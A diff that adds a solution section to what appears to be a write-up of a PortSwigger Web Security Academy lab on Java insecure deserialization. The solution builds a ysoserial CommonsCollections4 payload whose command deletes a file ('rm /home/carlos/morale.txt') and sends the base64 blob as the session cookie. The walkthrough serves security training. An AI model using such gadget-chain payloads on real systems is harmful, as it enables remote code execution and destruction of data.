@@ -222,3 +222,49 @@ In Java versions 16 and above, you need to set a series of command-line argument
 ```
 java -jar ysoserial-all.jar \ --add-opens=java.xml/com.sun.org.apache.xalan.internal.xsltc.trax=ALL-UNNAMED \ --add-opens=java.xml/com.sun.org.apache.xalan.internal.xsltc.runtime=ALL-UNNAMED \ --add-opens=java.base/java.net=ALL-UNNAMED \ --add-opens=java.base/java.util=ALL-UNNAMED \ [payload] '[command]'
 ```
+
+## Solution
+
+After logging in as user `wiener`, we see the cookie value is a base64 value starting with:
+
+```
+rO0[...]
+```
+
+which indicates it is java serialized data. 
+
+The hint tells us the command to use after downloading `ysoserial` from here:
+
+```
+https://github.com/frohoff/ysoserial/releases/download/v0.0.6/ysoserial-all.jar
+```
+
+Using the following command to create the payload:
+
+```
+java \
+   --add-opens=java.xml/com.sun.org.apache.xalan.internal.xsltc.trax=ALL-UNNAMED \
+   --add-opens=java.xml/com.sun.org.apache.xalan.internal.xsltc.runtime=ALL-UNNAMED \
+   --add-opens=java.base/java.net=ALL-UNNAMED \
+   --add-opens=java.base/java.util=ALL-UNNAMED \
+   -jar ysoserial-all.jar CommonsCollections4 'rm /home/carlos/morale.txt' | base64
+```
+
+which results in:
+
+```
+rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHl[...]dmEubGFuZy5JbnRlZ2VyEuKgpPeBhzgCAAFJAAV2YWx1ZXhyABBqYXZhLmxhbmcuTnVtYmVyhqyVHQuU4IsCAAB4cAAAAAFxAH4AKXg=
+```
+
+using this blob as a cookie value in any request using cookies:
+
+```
+GET /my-account?id=wiener HTTP/2
+Host: 0a71004203a291d2805e086000ca00d5.web-security-academy.net
+Cookie: session=[...]
+```
+
+
+returns 500 error but solves the lab which means the payload triggered correctly.
+
+
